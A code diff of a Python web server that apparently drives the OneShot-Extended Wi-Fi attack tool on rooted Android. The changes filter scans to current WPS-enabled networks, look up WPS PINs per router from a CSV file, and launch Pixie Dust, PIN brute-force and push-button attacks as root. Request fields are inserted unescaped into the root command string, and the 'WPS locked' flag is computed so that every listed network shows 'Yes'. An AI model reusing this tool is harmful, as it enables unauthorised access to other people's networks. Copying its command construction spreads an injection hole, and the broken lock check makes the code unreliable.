@@ -1,7 +1,5 @@
 #!/data/data/com.termux/files/usr/bin/python3
-# OneShot-Extended WebUI Server for Magisk (v8 - Fixed webroot)
-# Run with: su -c "/data/adb/oneshot-extended/webui-server.py"
-
+# OneShot-Extended WebUI Server for Magisk (v11 - Current networks only)
 import http.server
 import socketserver
 import subprocess
@@ -11,6 +9,7 @@ import signal
 import sys
 import re
 import threading
+import time
 
 PORT = 8080
 ONESHOT_DIR = "/data/adb/oneshot-extended"
@@ -93,86 +92,147 @@ class OneShotHandler(http.server.BaseHTTPRequestHandler):
             return {'success': False, 'message': str(e)}
     
     def scan_networks(self):
-        """Scan using Android's dumpsys wifi - works without aircrack-ng"""
+        """Scan using Android cmd wifi - shows ONLY CURRENT networks (Age < 10 sec)"""
         try:
-            # Trigger a scan using settings command
-            subprocess.run(['su', '-c', 'settings put global wifi_scan_threshold_scans 1'], capture_output=True, timeout=5)
+            # Trigger a fresh scan
+            subprocess.run(['su', '-c', 'cmd wifi start-scan'], capture_output=True, timeout=10)
+            time.sleep(5)  # Wait for scan to complete
             
-            # Get scan results from dumpsys
-            result = subprocess.run(['su', '-c', 'dumpsys wifi'], capture_output=True, text=True, timeout=10)
+            # Get scan results with Age column
+            result = subprocess.run(['su', '-c', 'cmd wifi list-scan-results'], capture_output=True, text=True, timeout=10)
             
             networks = []
             seen_bssids = set()
             
             if result.returncode == 0 and result.stdout:
-                # Parse dumpsys output for unique BSSIDs with their SSIDs
-                lines = result.stdout.split('\n')
+                lines = result.stdout.strip().split('\n')
                 
-                for i, line in enumerate(lines):
-                    # Look for BSSID patterns - match full MAC address
-                    bssid_match = re.search(r'([0-9A-Fa-f]{2}[:-]){5}([0-9A-Fa-f]{2})', line)
-                    if bssid_match:
-                        bssid = bssid_match.group(0).replace('-', ':').upper()
-                        if bssid == '00:00:00:00:00:00':
+                # Skip header line
+                for line in lines[1:]:
+                    if not line.strip():
+                        continue
+                    
+                    # Parse: BSSID  Freq  RSSI  Age  SSID  Flags
+                    parts = line.split()
+                    if len(parts) < 6:
+                        continue
+                    
+                    bssid = parts[0].upper()
+                    freq = parts[1]
+                    rssi = parts[2]
+                    age = parts[3]
+                    
+                    # Skip old networks (Age > 10 seconds)
+                    try:
+                        if float(age) > 10:
                             continue
-                        
-                        # Look for SSID in nearby lines (within 5 lines)
+                    except:
+                        pass
+                    
+                    # Find SSID (may have spaces, so look for flags starting with [)
+                    ssid = 'Hidden'
+                    flags = ''
+                    for i, part in enumerate(parts[4:], 4):
+                        if part.startswith('['):
+                            ssid = ' '.join(parts[4:i]) if i > 4 else 'Hidden'
+                            flags = ' '.join(parts[i:])
+                            break
+                    
+                    if not ssid or ssid == '':
                         ssid = 'Hidden'
-                        freq = 0
-                        rssi = '?'
-                        
-                        for j in range(max(0, i-3), min(len(lines), i+10)):
-                            context = lines[j]
-                            ssid_match = re.search(r'[Ss][Ss][Ii][Dd][:=\s]+"([^"]+)"', context)
-                            if ssid_match and ssid_match.group(1):
-                                ssid = ssid_match.group(1)
-                            
-                            freq_match = re.search(r'[Ff]requency[Mm]hz[:\s]+(\d+)', context)
-                            if freq_match:
-                                freq = int(freq_match.group(1))
-                            
-                            rssi_match = re.search(r'[Rr][Ss][Ss][Ii][Ii]?[:\s]+(-?\d+)', context)
-                            if rssi_match:
-                                rssi = rssi_match.group(1)
-                        
-                        if bssid not in seen_bssids and ssid:
-                            seen_bssids.add(bssid)
-                            
-                            # Convert frequency to channel
-                            channel = '?'
-                            if freq > 0:
-                                if 2412 <= freq <= 2484:
-                                    channel = str((freq - 2412) // 5 + 1)
-                                elif 5000 <= freq <= 5900:
-                                    channel = str((freq - 5000) // 5)
-                            
-                            networks.append({
-                                'bssid': bssid,
-                                'essid': ssid,
-                                'channel': channel,
-                                'rssi': rssi,
-                                'wps_locked': 'Unknown',
-                                'wps_version': '?'
-                            })
+                    
+                    # Skip if no WPS support or already seen
+                    if 'WPS' not in flags:
+                        continue
+                    
+                    if bssid in seen_bssids or bssid == '00:00:00:00:00:00':
+                        continue
+                    
+                    seen_bssids.add(bssid)
+                    
+                    # Convert frequency to channel
+                    channel = '?'
+                    if freq.isdigit():
+                        f = int(freq)
+                        if 2412 <= f <= 2484:
+                            channel = str((f - 2412) // 5 + 1)
+                        elif 5000 <= f <= 5900:
+                            channel = str((f - 5000) // 5)
+                    
+                    # Check if WPS is locked
+                    wps_locked = 'Yes' if 'WPS' in flags else 'No'
+                    
+                    networks.append({
+                        'bssid': bssid,
+                        'essid': ssid,
+                        'channel': channel,
+                        'rssi': rssi,
+                        'wps_locked': wps_locked,
+                        'wps_version': '?'
+                    })
             
-            # Sort by RSSI (strongest first) and limit
+            # Sort by signal strength (strongest first)
             networks.sort(key=lambda x: int(x['rssi']) if str(x['rssi']).lstrip('-').isdigit() else -100, reverse=True)
             
             return {
                 'success': True,
                 'networks': networks[:30],
-                'message': f'Found {len(networks)} networks'
+                'message': f'Found {len(networks)} CURRENT WPS networks'
             }
         except Exception as e:
             return {'success': False, 'message': str(e), 'networks': []}
+    
+    def get_pin_from_csv(self, bssid):
+        """Look up PIN for BSSID in pins.csv"""
+        try:
+            pins_file = f'{ONESHOT_DIR}/pins.csv'
+            if not os.path.exists(pins_file):
+                return None
+            
+            bssid_clean = bssid.lower().replace(':', '').replace('-', '')
+            
+            with open(pins_file, 'r') as f:
+                for line in f:
+                    line = line.strip()
+                    if not line or line.startswith('#'):
+                        continue
+                    
+                    # Format: BSSID,PIN or BSSID:PIN
+                    if ',' in line:
+                        parts = line.split(',')
+                        if len(parts) >= 2:
+                            csv_bssid = parts[0].lower().replace(':', '').replace('-', '')
+                            pin = parts[1].strip()
+                        else:
+                            continue
+                    elif ':' in line:
+                        parts = line.split(':')
+                        csv_bssid = parts[0].lower().replace(':', '').replace('-', '')
+                        pin = parts[1].strip() if len(parts) > 1 else ''
+                    else:
+                        continue
+                    
+                    if csv_bssid == bssid_clean:
+                        return pin
+        except Exception as e:
+            print(f"PIN lookup error: {e}")
+        return None
     
     def start_attack(self, data):
         attack_type = data.get('type', 'pixie')
         interface = data.get('interface', 'wlan0')
         bssid = data.get('bssid', '')
+        pin = data.get('pin', '')
         
         if not bssid:
             return {'success': False, 'message': 'No BSSID provided'}
+        
+        # Auto-select PIN from CSV if not provided
+        if not pin and attack_type == 'bruteforce':
+            csv_pin = self.get_pin_from_csv(bssid)
+            if csv_pin:
+                pin = csv_pin
+                print(f"Auto-selected PIN from CSV for {bssid}: {pin}")
         
         cmd = f'{ONESHOT_DIR}/run-root.sh -i {interface} -b {bssid}'
         
@@ -180,6 +240,8 @@ class OneShotHandler(http.server.BaseHTTPRequestHandler):
             cmd += ' -K'
         elif attack_type == 'bruteforce':
             cmd += ' --bruteforce'
+            if pin:
+                cmd += f' -p {pin}'
         elif attack_type == 'pbc':
             cmd += ' --pbc'
         
@@ -209,13 +271,12 @@ class OneShotHandler(http.server.BaseHTTPRequestHandler):
             except Exception as e:
                 return {'success': False, 'message': str(e)}
         return {'success': False, 'message': 'No attack running'}
-
+    
     def start_server_endpoint(self):
-        """Start a NEW server process using root - this one will keep running"""
+        """Start a NEW server process using root"""
         try:
-            # Start a completely new server process in background using su
             subprocess.Popen(
-                ['su', '-c', 'nohup python3 /data/adb/oneshot-extended/webui-server.py > /data/local/tmp/server.log 2>&1 &'],
+                ['su', '-c', 'nohup /data/data/com.termux/files/usr/bin/python3 /data/adb/oneshot-extended/webui-server.py > /data/local/tmp/server.log 2>&1 &'],
                 stdout=subprocess.DEVNULL,
                 stderr=subprocess.DEVNULL,
                 start_new_session=True
@@ -223,28 +284,21 @@ class OneShotHandler(http.server.BaseHTTPRequestHandler):
             return {'success': True, 'message': 'Server starting in background...'}
         except Exception as e:
             return {'success': False, 'message': str(e)}
-
+    
     def stop_server_endpoint(self):
         """Kill ALL webui-server.py processes using pkill"""
         try:
-            # Use pkill via su to kill all server processes
-            subprocess.run(
-                ['su', '-c', 'pkill -9 -f webui-server.py'],
-                capture_output=True,
-                timeout=5
-            )
-            # Schedule this server to exit after sending response
+            subprocess.run(['su', '-c', 'pkill -9 -f webui-server'], capture_output=True, timeout=5)
             threading.Thread(target=self.shutdown_self).start()
             return {'success': True, 'message': 'Server stopping...'}
         except Exception as e:
             return {'success': False, 'message': str(e)}
-
+    
     def shutdown_self(self):
         """Shutdown this server process"""
-        import time
-        time.sleep(1)  # Let response send
+        time.sleep(1)
         os._exit(0)
-
+    
     def log_message(self, format, *args):
         pass
 
